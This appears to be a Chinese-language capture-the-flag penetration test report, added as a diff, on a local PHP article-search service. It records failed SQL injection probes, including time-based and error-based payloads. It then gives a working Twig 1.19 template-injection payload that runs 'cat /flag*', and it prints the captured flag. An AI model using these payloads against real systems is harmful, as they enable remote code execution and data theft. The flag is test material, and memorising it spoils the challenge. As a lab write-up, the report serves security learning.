@@ -1,0 +1,106 @@
+# PHP 服务文章搜索功能渗透测试报告
+
+## 1. 任务概述
+
+### 1.1 测试目标
+对目标地址 `http://127.0.0.1:8080/` 的 PHP 服务进行渗透测试，核心交付物为获取 flag 字符串。测试重点围绕用户提示的文章搜索功能展开，验证是否存在 SQL 注入、服务端模板注入 (SSTI) 或命令注入等安全缺陷。
+
+### 1.2 执行计划
+测试流程分为四个阶段：
+1. 根路径响应体深度分析与搜索入口定位
+2. 文章搜索功能 SQL 注入漏洞验证
+3. 文章搜索功能 SSTI 漏洞验证
+4. 渗透测试结果汇总与 RISK 记录输出
+
+## 2. 执行过程与结果
+
+### 2.1 搜索入口定位 (Task 1-1-1)
+
+**执行动作**: 使用 `do_http_request` 发送 GET 请求至 `http://127.0.0.1:8080/`，解析 HTML 结构。
+
+**关键发现**:
+- 确认文章搜索入口为 `POST /`，参数名为 `name`
+- 页面提示文本: "Check article availability. Type the name or model."
+- 服务指纹: Apache/2.4.54 (Debian) + PHP/7.4.33
+- 响应体大小: 324 字节，无 JavaScript 或隐藏 API 端点
+
+**结论**: 搜索功能已定位，后续直接对 `POST /` 的 `name` 参数开展注入验证。
+
+### 2.2 SQL 注入漏洞验证 (Task 1-2)
+
+**执行动作**: 对 `POST / name` 参数依次执行以下测试：
+1. 基线测试: `name=test`
+2. 布尔盲注 OR: `name=test' OR '1'='1`
+3. 布尔盲注 AND: `name=test' AND '1'='2`
+4. 时间盲注: `name=test' AND SLEEP(5)-- -`
+5. 报错注入: `name=test' AND extractvalue(1,concat(0x7e,version()))-- -`
+
+**观测结果**:
+- 所有 Payload 均被原样回显到响应体中（如 `<strong>test' OR '1'='1 is in stock!</strong>`）
+- 无数据库错误信息返回
+- 无响应时间异常延迟（SLEEP 未生效）
+- 响应体长度变化仅与 Payload 字符串长度相关，无数据行数差异
+
+**额外发现**: 响应体包含 `Twig version: 1.19.0` 及 `Loaded extension: core, escaper, optimizer`，确认目标使用 Twig 模板引擎。
+
+**结论**: SQL 注入路径排除，输入未被拼接至 SQL 查询。鉴于 Twig 版本暴露且为旧版，转向 SSTI 验证。
+
+### 2.3 SSTI 漏洞验证与 Flag 获取 (Task 1-3)
+
+**步骤 1 - 模板表达式验证**:
+- Payload: `name={{7*7}}`
+- 响应: `<strong>49 is in stock! Come back and test another one.</strong>`
+- 结论: 模板表达式被服务端解析，确认 SSTI 漏洞存在
+
+**步骤 2 - RCE 利用与 Flag 读取**:
+- Payload: `name={{_self.env.registerUndefinedFilterCallback('exec')}}{{_self.env.getFilter('cat /flag*')|raw}}`
+- 响应: `<strong>"flag{af836647-517f-415a-a0a8-90b9bd2115e7}" is in stock! Come back and test another one.</strong>`
+- 结论: 成功通过 Twig SSTI 执行系统命令并读取 flag
+
+**获取 Flag**: `flag{af836647-517f-415a-a0a8-90b9bd2115e7}`
+
+### 2.4 结果汇总与 RISK 记录 (Task 1-4)
+
+**已确认漏洞**:
+- 类型: Twig SSTI Remote Code Execution
+- 严重度: High
+- 触发参数: `name`
+- 已通过 `cybersecurity-risk` 工具输出结构化记录
+
+**否定结论**:
+- SQL 注入: 布尔/时间/报错注入均无异常响应，路径已排除
+- 命令注入: 因 SSTI 已获取 flag，跳过验证
+- 敏感文件枚举: 因 SSTI 已获取 flag，跳过验证
+
+## 3. 漏洞详情
+
+### 3.1 Twig 服务端模板注入 (SSTI) RCE
+
+| 属性 | 值 |
+|------|-----|
+| 目标 | http://127.0.0.1:8080/ |
+| 漏洞类型 | RCE (Server-Side Template Injection) |
+| 严重度 | High |
+| 触发参数 | name (POST) |
+| 模板引擎 | Twig 1.19.0 |
+| 验证 Payload | `{{7*7}}` -> 返回 49 |
+| 利用 Payload | `{{_self.env.registerUndefinedFilterCallback('exec')}}{{_self.env.getFilter('cat /flag*')\|raw}}` |
+
+**漏洞成因**: POST `/` 的 `name` 参数未过滤直接传入 Twig 1.19.0 模板引擎渲染，攻击者可注入模板表达式执行任意系统命令。
+
+**复现步骤**:
+1. 向 `http://127.0.0.1:8080/` 发送 POST 请求，body 为 `name={{7*7}}`
+2. 观察响应体包含计算结果 `49`，确认模板注入
+3. 发送 RCE Payload 执行 `cat /flag*` 命令
+4. 从响应体中提取 flag 值
+
+## 4. 结论
+
+本次渗透测试成功达成目标：
+
+1. 通过 SSTI 漏洞获取 Flag: `flag{af836647-517f-415a-a0a8-90b9bd2115e7}`
+2. 确认 POST `/` name 参数存在 Twig 1.19.0 模板注入 RCE 漏洞
+3. 排除 SQL 注入可能性
+4. 所有已确认漏洞均已输出结构化 RISK 记录
+
+测试流程完整闭环，交付物明确。
